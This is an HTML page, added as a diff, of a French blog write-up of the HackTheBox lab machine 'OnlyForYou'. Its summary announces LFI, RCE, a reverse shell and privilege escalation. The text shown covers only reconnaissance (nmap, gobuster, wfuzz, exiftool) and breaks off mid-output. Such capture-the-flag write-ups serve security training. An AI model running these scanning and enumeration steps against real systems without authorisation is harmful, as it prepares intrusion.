@@ -1,0 +1,1037 @@
+<!DOCTYPE html>
+<html lang="fr-FR">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, minimum-scale=1.0" />
+<meta name="author" content="6r3g">
+<meta name="description" content="**OnlyForYou** une box medium avec de la reconnaissance qui nous conduit à une appli en beta vulnérable.Une LFI qui mène au code de l&#39;appli principale qui va permettre une RCE et nous donner un shell. Ensuite, il fallait pivoter pour pouvoir reprendre la reconnaissance et exploiter les vulns sur les applis n&#39;écoutant qu&#39;en local. Par la suite, une SQLi qui nous donne un mot de passe utilisateur. Enfin pour le flag root, ce sera via PIP.">
+<meta name="keywords" content="htb, onlyforyou, neo4j, lfi, sqli, chisel">
+<title>HTB - OnlyForYou | BLOG.6R3G.FR</title>
+<link rel="preload" href="/fonts/ibm-plex-mono-latin-400-normal.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="stylesheet" href="/css/main.min.90a2fbb3a1e868c2a3b4f7c3209b7f66575418c52679083333b12a1d0c164bc9.css" integrity="sha256-kKL7s6HoaMKjtPfDIJt/ZldUGMUmeQgzM7EqHQwWS8k=">
+
+<style type="text/css" media="screen">
+  @media (prefers-color-scheme: dark) { 
+    /* Sober, high-contrast syntax colours for RFCish.
+   Text stays black (or light grey in dark mode); keywords are bold,
+   comments italic. A few muted colours separate strings, numbers and names.
+   Every colour keeps a contrast ratio of at least 4.5:1 on the page background. */
+/* PreWrapper */ .chroma { color: var(--fg); background-color: transparent; }
+/* Error: the lexer is often wrong on config files, do not highlight */ .chroma .err { color: inherit; background: none; }
+/* LineHighlight */ .chroma .hl { background-color: #333333; }
+/* LineNumbers */ .chroma .lnt, .chroma .ln { white-space: pre; user-select: none; margin-right: 0.4em; padding: 0 0.4em; color: #a8a8a8; }
+/* LineTable */ .chroma .lntable, .chroma .lntd { border-spacing: 0; padding: 0; margin: 0; border: 0; vertical-align: top; }
+/* Line links */ .chroma .lnlinks { outline: none; text-decoration: none; color: inherit; }
+/* Keywords */ .chroma .k, .chroma .kc, .chroma .kd, .chroma .kn, .chroma .kp, .chroma .kr, .chroma .kt { color: #ffffff; font-weight: 700; }
+/* Comments */ .chroma .c, .chroma .ch, .chroma .cm, .chroma .c1, .chroma .cs, .chroma .cp, .chroma .cpf { color: #a8a8a8; font-style: italic; }
+/* Strings */ .chroma .s, .chroma .sa, .chroma .sb, .chroma .sc, .chroma .dl, .chroma .sd, .chroma .s2, .chroma .se, .chroma .sh, .chroma .si, .chroma .sx, .chroma .sr, .chroma .s1, .chroma .ss { color: #8fd19e; }
+/* Numbers and literals */ .chroma .m, .chroma .mb, .chroma .mf, .chroma .mh, .chroma .mi, .chroma .il, .chroma .mo, .chroma .l, .chroma .ld { color: #f2b46d; }
+/* Functions, classes, builtins, tags */ .chroma .nf, .chroma .fm, .chroma .nc, .chroma .nb, .chroma .bp, .chroma .nt, .chroma .nd, .chroma .ne, .chroma .nn { color: #c9aefc; }
+/* Attributes, properties, variables */ .chroma .na, .chroma .py, .chroma .nv, .chroma .vc, .chroma .vg, .chroma .vi, .chroma .no { color: #e8c886; }
+/* Diff */ .chroma .gd { color: #ff8f86; } .chroma .gi { color: #8fd19e; }
+/* Generic */ .chroma .ge { font-style: italic; } .chroma .gs { font-weight: 700; } .chroma .gh, .chroma .gu { font-weight: 700; } .chroma .gp { color: #a8a8a8; user-select: none; }
+
+  }
+  @media (prefers-color-scheme: light) { 
+    /* Sober, high-contrast syntax colours for RFCish.
+   Text stays black (or light grey in dark mode); keywords are bold,
+   comments italic. A few muted colours separate strings, numbers and names.
+   Every colour keeps a contrast ratio of at least 4.5:1 on the page background. */
+/* PreWrapper */ .chroma { color: var(--fg); background-color: transparent; }
+/* Error: the lexer is often wrong on config files, do not highlight */ .chroma .err { color: inherit; background: none; }
+/* LineHighlight */ .chroma .hl { background-color: #e3e3e3; }
+/* LineNumbers */ .chroma .lnt, .chroma .ln { white-space: pre; user-select: none; margin-right: 0.4em; padding: 0 0.4em; color: #595959; }
+/* LineTable */ .chroma .lntable, .chroma .lntd { border-spacing: 0; padding: 0; margin: 0; border: 0; vertical-align: top; }
+/* Line links */ .chroma .lnlinks { outline: none; text-decoration: none; color: inherit; }
+/* Keywords */ .chroma .k, .chroma .kc, .chroma .kd, .chroma .kn, .chroma .kp, .chroma .kr, .chroma .kt { color: #000000; font-weight: 700; }
+/* Comments */ .chroma .c, .chroma .ch, .chroma .cm, .chroma .c1, .chroma .cs, .chroma .cp, .chroma .cpf { color: #595959; font-style: italic; }
+/* Strings */ .chroma .s, .chroma .sa, .chroma .sb, .chroma .sc, .chroma .dl, .chroma .sd, .chroma .s2, .chroma .se, .chroma .sh, .chroma .si, .chroma .sx, .chroma .sr, .chroma .s1, .chroma .ss { color: #0b5a1e; }
+/* Numbers and literals */ .chroma .m, .chroma .mb, .chroma .mf, .chroma .mh, .chroma .mi, .chroma .il, .chroma .mo, .chroma .l, .chroma .ld { color: #8a3a00; }
+/* Functions, classes, builtins, tags */ .chroma .nf, .chroma .fm, .chroma .nc, .chroma .nb, .chroma .bp, .chroma .nt, .chroma .nd, .chroma .ne, .chroma .nn { color: #5b2a86; }
+/* Attributes, properties, variables */ .chroma .na, .chroma .py, .chroma .nv, .chroma .vc, .chroma .vg, .chroma .vi, .chroma .no { color: #6b4a00; }
+/* Diff */ .chroma .gd { color: #a30000; } .chroma .gi { color: #0b5a1e; }
+/* Generic */ .chroma .ge { font-style: italic; } .chroma .gs { font-weight: 700; } .chroma .gh, .chroma .gu { font-weight: 700; } .chroma .gp { color: #595959; user-select: none; }
+ 
+  }
+</style>
+<style>
+   
+  :root { --label-figure: "Figure"; --label-colon: " :"; }
+</style>
+<link rel="icon" href="/img/favicon.ico" type="image/x-icon" />
+</head>
+<body>
+<header>
+<div>
+	<a class="title" href="/">BLOG.6R3G.FR</a>
+  </div>
+  <div>
+  
+  
+  <nav>
+  <input type="checkbox" id="menu-toggle" class="menu-toggle">
+  <label for="menu-toggle" class="hamburger" aria-label="Menu">☰</label>
+  <ul class="nav-links"><li><a class="menu" href="/">BLOG</a></li><li><a class="menu" href="https://notes.6r3g.fr/">NOTES</a></li></ul>
+</nav>
+
+</div>
+</header>
+<main><article>
+    <section class="rfc-front">
+	<div class="rfc-header">
+		<div>
+			<div>Statut : PUBLIÉ</div>
+			<div>Aussi en : Null</div>
+			<div>Catégorie : <a href="/categories/write-up/">Write-Up</a></div>
+		</div>
+		<div class="right">
+			<div>6r3g</div>
+			<div>août 2023</div>
+			<div>Série : <a href="/series/hackthebox/">HackTheBox</a></div>
+		</div>
+	</div>
+
+	<h1 class="rfc-title">HTB - OnlyForYou</h1>
+<ul class="tags post-tags">
+  <li><a href="/tags/htb/">#htb</a></li>
+  <li><a href="/tags/onlyforyou/">#onlyforyou</a></li>
+  <li><a href="/tags/neo4j/">#neo4j</a></li>
+  <li><a href="/tags/lfi/">#lfi</a></li>
+  <li><a href="/tags/sqli/">#sqli</a></li>
+  <li><a href="/tags/chisel/">#chisel</a></li>
+</ul>
+	<h2 class="nocount" id="abstract">Résumé</h2>
+	<p><strong>OnlyForYou</strong> une box medium avec de la reconnaissance qui nous conduit à une appli en beta vulnérable.Une LFI qui mène au code de l&rsquo;appli principale qui va permettre une RCE et nous donner un shell. Ensuite, il fallait pivoter pour pouvoir reprendre la reconnaissance et exploiter les vulns sur les applis n&rsquo;écoutant qu&rsquo;en local. Par la suite, une SQLi qui nous donne un mot de passe utilisateur. Enfin pour le flag root, ce sera via PIP.</p>
+	<h2 class="nocount" id="status">Statut de ce document</h2>
+	<p>Ce document est une note personnelle publiée à titre informatif. Il ne constitue pas une norme.
+	</p>
+	<h2 class="nocount" id="copyright">Droits d’auteur</h2>
+	<p>6r3g © 2026</p>
+	<h2 class="nocount" id="toc">Table des matières</h2>
+<nav class="toc" aria-label="Table des matières">
+<a class="l2" href="#en-bref"><span class="t">1.  En bref</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#reconnaissance"><span class="t">2.  Reconnaissance</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#scans"><span class="t">2.1.  Scans</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#only4youhtb"><span class="t">2.2.  only4you.htb</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#gobuster-pour-directories"><span class="t">2.2.1.  Gobuster pour directories</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#ffuf-pour-sous-domaines"><span class="t">2.3.  ffuf pour sous domaines</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#betaonly4youhtb"><span class="t">2.4.  beta.only4you.htb</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#gobuster-pour-directories-1"><span class="t">2.4.1.  Gobuster pour directories</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#heading"><span class="t">2.4.2.  /</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#resize"><span class="t">2.4.3.  /resize</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#convert"><span class="t">2.4.4.  /convert</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#list"><span class="t">2.4.5.  /list</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#download"><span class="t">2.4.6.  /download</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#source"><span class="t">2.4.7.  /source</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#lfir"><span class="t">3.  LFI/R</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#beta--analyse-du-code"><span class="t">3.1.  beta : analyse du code</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#rce"><span class="t">4.  RCE</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#reverse-shell"><span class="t">5.  Reverse shell</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#pivoting"><span class="t">6.  Pivoting</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#tunnel-inverse-avec-chisel"><span class="t">6.1.  Tunnel inverse avec Chisel</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#scans-sur-le-localhost"><span class="t">6.2.  Scans sur le localhost</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#neo4j-sur-1270017474"><span class="t">6.3.  Neo4j sur 127.0.0.1:7474</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#appli-web-sur-1270018001"><span class="t">6.4.  Appli web sur 127.0.0.1:8001</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#sqli"><span class="t">7.  SQLi</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#cyphermap"><span class="t">7.0.1.  Cyphermap</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l4" href="#hacktricks"><span class="t">7.0.2.  HackTricks</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#ssh-avec-john"><span class="t">8.  SSH avec John</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l2" href="#pip-to-root"><span class="t">9.  PIP to root</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#gogs-sur-1270013000"><span class="t">9.1.  Gogs sur 127.0.0.1:3000</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+<a class="l3" href="#chemin-non-contraint"><span class="t">9.2.  Chemin non contraint</span><span class="lead" aria-hidden="true"></span><span class="s" aria-hidden="true">§</span></a>
+</nav>
+</section>
+
+<section class="content">
+	<h2 id="en-bref">En bref<a class="pil" href="#en-bref" aria-label="Lien vers cette section">§</a></h2><p>Parce qu&rsquo;un petit dessin vaut mieux qu&rsquo;un long discours, ci-après le chemin critique suivi :</p>
+<figure class="photo" id="fig-0">
+<a class="zoom-in" href="#zoom-0" aria-label="Agrandir l’image"><img src="/img/HTB-OnlyForYou-20_hu_793a632ee787d617.webp" alt="" width="1304" height="617" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-0" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-0"><span>[fermer]</span></a>
+<img src="/img/HTB-OnlyForYou-20.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-OnlyForYou-20.png">Ouvrir le fichier original</a>
+</div><h2 id="reconnaissance">Reconnaissance<a class="pil" href="#reconnaissance" aria-label="Lien vers cette section">§</a></h2><h3 id="scans">Scans<a class="pil" href="#scans" aria-label="Lien vers cette section">§</a></h3><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-p-</span> <span class="l">--min-rate=1000</span> 10.10.11.210
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Starting</span> Nmap 7.93 <span class="o">(</span> <span class="nf">https://nmap.org</span> <span class="o">)</span> at 2023-08-11 20:08 CEST
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> scan report for 10.10.11.210
+</span></span><span class="line"><span class="cl"><span class="nf">Host</span> is up <span class="o">(</span><span class="nf">0.040s</span> latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl"><span class="nf">Not</span> shown: 65533 closed tcp ports <span class="o">(</span><span class="nf">reset</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>   STATE SERVICE
+</span></span><span class="line"><span class="cl"><span class="nf">22/tcp</span> open  ssh
+</span></span><span class="line"><span class="cl"><span class="nf">80/tcp</span> open  http
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> done: 1 IP address <span class="o">(</span><span class="nf">1</span> host up<span class="o">)</span> scanned in 17.12 seconds
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">nmap</span> <span class="l">-sCV</span> <span class="l">-p</span> 22,80 10.10.11.210
+</span></span><span class="line"><span class="cl"><span class="nf">Starting</span> Nmap 7.93 <span class="o">(</span> <span class="nf">https://nmap.org</span> <span class="o">)</span> at 2023-08-11 20:09 CEST
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> scan report for 10.10.11.210
+</span></span><span class="line"><span class="cl"><span class="nf">Host</span> is up <span class="o">(</span><span class="nf">0.035s</span> latency<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">PORT</span>   STATE SERVICE VERSION
+</span></span><span class="line"><span class="cl"><span class="nf">22/tcp</span> open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.5 <span class="o">(</span><span class="nf">Ubuntu</span> Linux<span class="o">;</span> <span class="nf">protocol</span> 2.0<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span> <span class="nf">ssh-hostkey:</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span>   <span class="nf">3072</span> e883e0a9fd43df38198aaa35438411ec <span class="o">(</span><span class="nf">RSA</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_</span>  256 445f7aa377690a77789b04e09f11db80 <span class="o">(</span><span class="nf">ED25519</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">80/tcp</span> open  http    nginx 1.18.0 <span class="o">(</span><span class="nf">Ubuntu</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-server-header:</span> nginx/1.18.0 <span class="o">(</span><span class="nf">Ubuntu</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="o">|</span><span class="nf">_http-title:</span> Did not follow redirect to http://only4you.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">Service</span> Info: OS: Linux<span class="o">;</span> <span class="nf">CPE:</span> cpe:/o:linux:linux_kernel
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Service</span> detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+</span></span><span class="line"><span class="cl"><span class="nf">Nmap</span> done: 1 IP address <span class="o">(</span><span class="nf">1</span> host up<span class="o">)</span> scanned in 9.58 seconds
+</span></span></code></pre></div><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">echo</span> <span class="l">-n</span> <span class="s1">&#39;10.10.11.210 only4you.htb &#39;</span> <span class="o">&gt;&gt;</span> /etc/hosts
+</span></span></code></pre></div><h3 id="only4youhtb">only4you.htb<a class="pil" href="#only4youhtb" aria-label="Lien vers cette section">§</a></h3><p>site vitrine, à priori rien d&rsquo;interressant dans la source html.</p>
+<h4 id="gobuster-pour-directories">Gobuster pour directories<a class="pil" href="#gobuster-pour-directories" aria-label="Lien vers cette section">§</a></h4><p>Sub directory, rien</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">gobuster</span> dir <span class="l">-w</span> <span class="o">`</span><span class="nf">fzf-wordlists</span><span class="o">`</span> <span class="l">-u</span> http://only4you.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Gobuster</span> v3.5
+</span></span><span class="line"><span class="cl"><span class="nf">by</span> OJ Reeves <span class="o">(</span><span class="nf">@TheColonial</span><span class="o">)</span> <span class="o">&amp;</span> <span class="nf">Christian</span> Mehlmauer <span class="o">(</span><span class="nf">@firefart</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Url:                     http://only4you.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Method:                  GET
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Threads:                 10
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Wordlist:                /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Negative Status codes:   404
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> User Agent:              gobuster/3.5
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Timeout:                 10s
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/11</span> 20:21:30 Starting gobuster in directory enumeration mode
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Progress:</span> 92726 / 220561 <span class="o">(</span><span class="nf">42.04%</span><span class="o">)</span>^C
+</span></span><span class="line"><span class="cl"><span class="nf">[!]</span> Keyboard interrupt detected, terminating.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/11</span> 20:29:09 Finished
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span></code></pre></div><h3 id="ffuf-pour-sous-domaines">ffuf pour sous domaines<a class="pil" href="#ffuf-pour-sous-domaines" aria-label="Lien vers cette section">§</a></h3><p>On trouve le sous-domaine <code>beta</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">wfuzz</span> <span class="l">-u</span> http://10.10.11.210 <span class="l">-H</span> <span class="s2">&#34;Host: FUZZ.only4you.htb&#34;</span> <span class="l">-w</span> <span class="o">`</span><span class="nf">fzf-wordlists</span><span class="o">`</span> <span class="l">--hh</span> <span class="nf">178</span>
+</span></span><span class="line"><span class="cl"><span class="nf">********************************************************</span>
+</span></span><span class="line"><span class="cl"><span class="nf">*</span> Wfuzz 3.1.0 - The Web Fuzzer                         *
+</span></span><span class="line"><span class="cl"><span class="nf">********************************************************</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Target:</span> http://10.10.11.210/
+</span></span><span class="line"><span class="cl"><span class="nf">Total</span> requests: 4989
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">=====================================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">ID</span>           Response   Lines    Word       Chars       Payload
+</span></span><span class="line"><span class="cl"><span class="nf">=====================================================================</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">000000033:</span>   200        51 L     145 W      2190 Ch     <span class="s2">&#34;beta&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">Total</span> time: 0
+</span></span><span class="line"><span class="cl"><span class="nf">Processed</span> Requests: 4989
+</span></span><span class="line"><span class="cl"><span class="nf">Filtered</span> Requests: 4988
+</span></span><span class="line"><span class="cl"><span class="nf">Requests/sec.:</span> 0
+</span></span></code></pre></div><p>Ajout du nouveau nom à mon <code>/etc/hosts</code></p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">echo</span> <span class="l">-n</span> <span class="s1">&#39;beta.only4you.htb &#39;</span> <span class="o">&gt;&gt;</span> /etc/hosts
+</span></span></code></pre></div><h3 id="betaonly4youhtb">beta.only4you.htb<a class="pil" href="#betaonly4youhtb" aria-label="Lien vers cette section">§</a></h3><h4 id="gobuster-pour-directories-1">Gobuster pour directories<a class="pil" href="#gobuster-pour-directories-1" aria-label="Lien vers cette section">§</a></h4><div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">gobuster</span> dir <span class="l">-w</span> <span class="o">`</span><span class="nf">fzf-wordlists</span><span class="o">`</span> <span class="l">-u</span> http://beta.only4you.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">Gobuster</span> v3.5
+</span></span><span class="line"><span class="cl"><span class="nf">by</span> OJ Reeves <span class="o">(</span><span class="nf">@TheColonial</span><span class="o">)</span> <span class="o">&amp;</span> <span class="nf">Christian</span> Mehlmauer <span class="o">(</span><span class="nf">@firefart</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Url:                     http://beta.only4you.htb/
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Method:                  GET
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Threads:                 10
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Wordlist:                /usr/share/seclists/Discovery/Web-Content/directory-list-2.3-medium.txt
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Negative Status codes:   404
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> User Agent:              gobuster/3.5
+</span></span><span class="line"><span class="cl"><span class="nf">[+]</span> Timeout:                 10s
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/11</span> 20:47:43 Starting gobuster in directory enumeration mode
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">/download</span>             <span class="o">(</span><span class="nf">Status:</span> 405<span class="o">)</span> [Size: 683]
+</span></span><span class="line"><span class="cl"><span class="nf">/list</span>                 <span class="o">(</span><span class="nf">Status:</span> 200<span class="o">)</span> [Size: 5934]
+</span></span><span class="line"><span class="cl"><span class="nf">/source</span>               <span class="o">(</span><span class="nf">Status:</span> 200<span class="o">)</span> [Size: 12127]
+</span></span><span class="line"><span class="cl"><span class="nf">/convert</span>              <span class="o">(</span><span class="nf">Status:</span> 200<span class="o">)</span> [Size: 2760]
+</span></span><span class="line"><span class="cl"><span class="nf">/resize</span>               <span class="o">(</span><span class="nf">Status:</span> 200<span class="o">)</span> [Size: 2984]
+</span></span><span class="line"><span class="cl"><span class="nf">Progress:</span> 76167 / 220561 <span class="o">(</span><span class="nf">34.53%</span><span class="o">)</span>^C
+</span></span><span class="line"><span class="cl"><span class="nf">[!]</span> Keyboard interrupt detected, terminating.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span><span class="line"><span class="cl"><span class="nf">2023/08/11</span> 20:53:58 Finished
+</span></span><span class="line"><span class="cl"><span class="nf">===============================================================</span>
+</span></span></code></pre></div><p>Je passe en revue les différentes pages.</p>
+<h4 id="heading">/<a class="pil" href="#heading" aria-label="Lien vers cette section">§</a></h4><figure class="photo" id="fig-1">
+<a class="zoom-in" href="#zoom-1" aria-label="Agrandir l’image"><img src="/img/HTB-Only4you-1_hu_38d026ae5cfcddad.webp" alt="" width="917" height="357" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-1" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-1"><span>[fermer]</span></a>
+<img src="/img/HTB-Only4you-1.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Only4you-1.png">Ouvrir le fichier original</a>
+</div><h4 id="resize">/resize<a class="pil" href="#resize" aria-label="Lien vers cette section">§</a></h4><figure class="photo" id="fig-2">
+<a class="zoom-in" href="#zoom-2" aria-label="Agrandir l’image"><img src="/img/HTB-Only4you02-1_hu_7a5e1ee49b647110.webp" alt="" width="719" height="494" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-2" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-2"><span>[fermer]</span></a>
+<img src="/img/HTB-Only4you02-1.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Only4you02-1.png">Ouvrir le fichier original</a>
+</div><p>test avec un png le resize ne fait rien, ça redirige vers la même page
+test avec un jpeg, ça check la taille, doit faire plus que 700x700</p>
+<h4 id="convert">/convert<a class="pil" href="#convert" aria-label="Lien vers cette section">§</a></h4><figure class="photo" id="fig-3">
+<a class="zoom-in" href="#zoom-3" aria-label="Agrandir l’image"><img src="/img/HTB-Only4you-2_hu_bed7aa742c616f87.webp" alt="" width="880" height="496" loading="lazy" decoding="async"></a>
+</figure>
+<div class="zoom photo" id="zoom-3" role="dialog" aria-label="">
+<a class="zoom-close" href="#fig-3"><span>[fermer]</span></a>
+<img src="/img/HTB-Only4you-2.png" alt="" loading="lazy" decoding="async">
+<a class="zoom-orig" href="/img/HTB-Only4you-2.png">Ouvrir le fichier original</a>
+</div><p>le convert télécharge une image modifiée, plus petite que l&rsquo;originale et converti le png en jpeg.</p>
+<div class="highlight"><pre tabindex="0" class="chroma"><code class="language-shell" data-lang="shell"><span class="line"><span class="cl"><span class="gp">$ </span><span class="nf">exiftool</span> x6r3g.png
+</span></span><span class="line"><span class="cl"><span class="nf">ExifTool</span> Version Number         : 12.16
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Name                       : x6r3g.png
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Size                       : 32 KiB
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Modification Date/Time     : 2021:11:27 16:04:38+01:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Access Date/Time           : 2023:08:11 20:36:34+02:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Inode Change Date/Time     : 2023:08:11 20:36:49+02:00
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Permissions                : rwxrwxrwx
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Type                       : PNG
+</span></span><span class="line"><span class="cl"><span class="nf">File</span> Type Extension             : png
+</span></span><span class="line"><span class="cl"><span class="nf">MIME</span> Type                       : image/png
+</span></span><span class="line"><span class="cl"><span class="nf">Image</span> Width                     : 973
+</span></span><span class="line"><span class="cl"><span class="nf">Image</span> Height                    : 561
+</span></span><span class="line"><span class="cl"><span class="nf">Bit</span> Depth                       : 8
+</span></span><span class="line"><span class="cl"><span class="nf">Color</span> Type                      : RGB
+</span></span><span class="line"><span class="cl"><span class="nf">Compression</span>                     : Deflate/Inflate
+</span></span><span class="line"><span class="cl"><span class="nf">Filter</span>                          : Adaptive
+</span></span><span class="line"><span class="cl"><span class="nf">Interlace</span>                       : Noninterlaced
+</span></span><span class="line"><span class="cl"><span class="nf">Pixels</span> Per Unit X               : 3780
+</span></span><span class="line"><span class="cl"><span class="nf">Pixels</span> Per Unit Y               : 3780
+</span></span><span class="line"><span class="cl"><span class="nf">Pixel</span> Units                     : meters
+</span></span><span class="line"><span class="cl"><span class="nf">Image</span> Size                      : 973x561
